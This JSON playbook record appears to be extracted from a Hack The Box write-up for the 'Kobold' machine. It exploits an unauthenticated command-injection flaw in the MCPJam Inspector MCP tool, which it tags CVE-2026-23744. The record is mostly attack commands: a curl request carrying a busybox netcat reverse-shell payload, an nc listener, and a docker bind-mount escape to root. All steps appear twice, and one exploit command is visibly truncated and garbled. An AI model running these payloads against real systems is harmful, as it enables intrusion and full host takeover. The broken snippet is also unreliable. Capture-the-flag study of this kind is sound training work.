@@ -1,0 +1,315 @@
+{
+  "id": "momenbasel-htb-writeups-kobold-1c46b10",
+  "technique_id": "TECH-F6E3430C6DDD79E6",
+  "name": "Kobold",
+  "category": "misc",
+  "schema_category": "miscellaneous",
+  "subcategory": "general",
+  "platform": "Hack The Box",
+  "difficulty": "easy",
+  "os": "Linux",
+  "services": [
+    "http",
+    "https",
+    "ssh",
+    "docker"
+  ],
+  "technologies": [
+    "Node.js",
+    "Docker"
+  ],
+  "description": "Kobold targets MCPJam Inspector v1.4.2, a developer tool for testing Model Context Protocol (MCP) servers. The /api/mcp/connect endpoint passes the command field directly into Node.js child_process.spawn() with no authentication or sanitisation (CVE-2026-23744), giving unauthenticated RCE. Initial foothold lands as user ben. Privilege escalation is via a dormant docker group membership - newgrp docker activates it, after which a privileged container with the host root filesystem bind-mounted gives full root.",
+  "concept": "Kobold targets MCPJam Inspector v1.4.2, a developer tool for testing Model Context Protocol (MCP) servers. The /api/mcp/connect endpoint passes the command field directly into Node.js child_process.spawn() with no authentication or sanitisation (CVE-2026-23744), giving unauthenticated RCE. Initial foothold lands as user ben. Privilege escalation is via a dormant docker group membership - newgrp docker activates it, after which a privileged container with the host root filesystem bind-mounted gives full root.",
+  "objective": "Reproduce the documented solution for Kobold and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "CVE-2026-23744: Unauthenticated RCE in MCPJam Inspector /api/mcp/connect",
+    "child_process.spawn() command injection (Node.js)",
+    "MCP server registration as RCE primitive",
+    "Busybox reverse shell payload",
+    "Dormant docker group activation via newgrp",
+    "Docker container escape via host root bind mount"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [
+    "MCP / AI dev tooling expects \"trusted local environment\" - never expose to network.",
+    "child_process.spawn(userInput, ...) without an allowlist is RCE by design.",
+    "docker group membership = root equivalent. Sub-shells may not auto-load supplementary groups; newgrp re-evaluates /etc/group.",
+    "Container escape via bind-mounted host root is the canonical post-docker-group move - no kernel exploit, no breakout magic, just -v /:/host."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "momenbasel/htb-writeups",
+    "url": "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/easy/Kobold/README.md",
+    "author": "momenbasel",
+    "license": "MIT",
+    "path": "machines/easy/Kobold/README.md",
+    "commit": "a3a1efa73e3a935bc423941ac622fde48475b6c6",
+    "retrieved_at": "2026-11-23T21:43:43.357162+00:00",
+    "content_sha256": "38081fdd53a5bb0d3ec9511464c2797db90f742439aa61cf50c1bfe75d435e3e",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "external_writeups": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/easy/Kobold/README.md"
+    ],
+    "playbook_sha256": "fa68248599198e3a9b48d350464f494476e64741f445777043b2043f69e9a263",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 6,
+      "passed": 5,
+      "failed": 1,
+      "skipped": 0,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "bash",
+          "error": "bash: line 3: unexpected EOF while looking for matching `\"'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/easy/Kobold/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/momenbasel/htb-writeups/blob/a3a1efa73e3a935bc423941ac622fde48475b6c6/machines/easy/Kobold/README.md"
+  ],
+  "source_repository": "momenbasel/htb-writeups",
+  "author": "momenbasel",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/6 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-23T21:43:43.357245+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/6 snippets parsed; none executed.",
+  "when": {
+    "signals": [
+      "Kobold",
+      "general",
+      "Hack The Box"
+    ],
+    "services": [
+      "http",
+      "https",
+      "ssh",
+      "docker"
+    ],
+    "os": "Linux"
+  },
+  "steps": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Perform the documented 1. Recon step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC kobold.htb\n# 22/tcp  ssh\n# 80/tcp  http -> MCPJam Inspector v1.4.2",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. CVE-2026-23744 - Unauth RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2026-23744-unauth-rce",
+      "phase": "exploitation",
+      "title": "2. CVE-2026-23744 - Unauth RCE",
+      "action": "The vulnerability sits in the API endpoint that connects to MCP servers. Body is parsed and command is passed to child_process.spawn(command, args) with no auth, no allowlist: Listener catches shell as ben:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -X POST http://kobold.htb/api/mcp/connect \\\n  -H 'Content-Type: application/json' \\\n  -d @-  4444 -e /bin/sh\"]\n}\nJSON",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Privilege Escalation - Docker Group",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2026-23744-unauth-rce-command-2",
+      "phase": "exploitation",
+      "title": "2. CVE-2026-23744 - Unauth RCE (command 2)",
+      "action": "The vulnerability sits in the API endpoint that connects to MCP servers. Body is parsed and command is passed to child_process.spawn(command, args) with no auth, no allowlist: Listener catches shell as ben:",
+      "purpose": "",
+      "precondition": "",
+      "command": "nc -lvnp 4444\n# whoami -> ben",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Privilege Escalation - Docker Group",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-privilege-escalation-docker-group",
+      "phase": "privilege_escalation",
+      "title": "3. Privilege Escalation - Docker Group",
+      "action": "With docker group, escape to root:",
+      "purpose": "",
+      "precondition": "",
+      "command": "id\n# uid=1000(ben) gid=1000(ben) groups=1000(ben)\n\n# But supplementary groups not yet active in the spawned shell - check /etc/group\ngrep docker /etc/group\n# docker:x:998:ben\n\nnewgrp docker\nid\n# uid=1000(ben) ... groups=1000(ben),998(docker)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "PoC One-Liner",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-privilege-escalation-docker-group-command-2",
+      "phase": "privilege_escalation",
+      "title": "3. Privilege Escalation - Docker Group (command 2)",
+      "action": "With docker group, escape to root:",
+      "purpose": "",
+      "precondition": "",
+      "command": "docker run -v /:/host --rm -it alpine chroot /host bash\n# whoami -> root\ncat /root/root.txt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "PoC One-Liner",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "poc-one-liner",
+      "phase": "analysis",
+      "title": "PoC One-Liner",
+      "action": "Perform the documented PoC One-Liner step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "TARGET=kobold.htb; LHOST={target_ip}; LPORT=4444; \\\ncurl -s -X POST http://$TARGET/api/mcp/connect \\\n  -H 'Content-Type: application/json' \\\n  -d \"{\\\"name\\\":\\\"x\\\",\\\"command\\\":\\\"busybox\\\",\\\"args\\\":[\\\"sh\\\",\\\"-c\\\",\\\"busybox nc $LHOST $LPORT -e /bin/sh\\\"]}\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "1-recon",
+      "phase": "recon",
+      "title": "1. Recon",
+      "action": "Perform the documented 1. Recon step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "nmap -p- --min-rate=10000 -sV -sC kobold.htb\n# 22/tcp  ssh\n# 80/tcp  http -> MCPJam Inspector v1.4.2",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "2. CVE-2026-23744 - Unauth RCE",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2026-23744-unauth-rce",
+      "phase": "exploitation",
+      "title": "2. CVE-2026-23744 - Unauth RCE",
+      "action": "The vulnerability sits in the API endpoint that connects to MCP servers. Body is parsed and command is passed to child_process.spawn(command, args) with no auth, no allowlist: Listener catches shell as ben:",
+      "purpose": "",
+      "precondition": "",
+      "command": "curl -s -X POST http://kobold.htb/api/mcp/connect \\\n  -H 'Content-Type: application/json' \\\n  -d @-  4444 -e /bin/sh\"]\n}\nJSON",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Privilege Escalation - Docker Group",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "2-cve-2026-23744-unauth-rce-command-2",
+      "phase": "exploitation",
+      "title": "2. CVE-2026-23744 - Unauth RCE (command 2)",
+      "action": "The vulnerability sits in the API endpoint that connects to MCP servers. Body is parsed and command is passed to child_process.spawn(command, args) with no auth, no allowlist: Listener catches shell as ben:",
+      "purpose": "",
+      "precondition": "",
+      "command": "nc -lvnp 4444\n# whoami -> ben",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "3. Privilege Escalation - Docker Group",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-privilege-escalation-docker-group",
+      "phase": "privilege_escalation",
+      "title": "3. Privilege Escalation - Docker Group",
+      "action": "With docker group, escape to root:",
+      "purpose": "",
+      "precondition": "",
+      "command": "id\n# uid=1000(ben) gid=1000(ben) groups=1000(ben)\n\n# But supplementary groups not yet active in the spawned shell - check /etc/group\ngrep docker /etc/group\n# docker:x:998:ben\n\nnewgrp docker\nid\n# uid=1000(ben) ... groups=1000(ben),998(docker)",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "PoC One-Liner",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "3-privilege-escalation-docker-group-command-2",
+      "phase": "privilege_escalation",
+      "title": "3. Privilege Escalation - Docker Group (command 2)",
+      "action": "With docker group, escape to root:",
+      "purpose": "",
+      "precondition": "",
+      "command": "docker run -v /:/host --rm -it alpine chroot /host bash\n# whoami -> root\ncat /root/root.txt",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "PoC One-Liner",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "poc-one-liner",
+      "phase": "analysis",
+      "title": "PoC One-Liner",
+      "action": "Perform the documented PoC One-Liner step.",
+      "purpose": "",
+      "precondition": "",
+      "command": "TARGET=kobold.htb; LHOST={target_ip}; LPORT=4444; \\\ncurl -s -X POST http://$TARGET/api/mcp/connect \\\n  -H 'Content-Type: application/json' \\\n  -d \"{\\\"name\\\":\\\"x\\\",\\\"command\\\":\\\"busybox\\\",\\\"args\\\":[\\\"sh\\\",\\\"-c\\\",\\\"busybox nc $LHOST $LPORT -e /bin/sh\\\"]}\"",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "nmap",
+    "curl",
+    "netcat",
+    "docker"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-23T21:43:43.360167+00:00",
+  "updated_at": "2026-11-26T10:05:40.922995+00:00"
+}
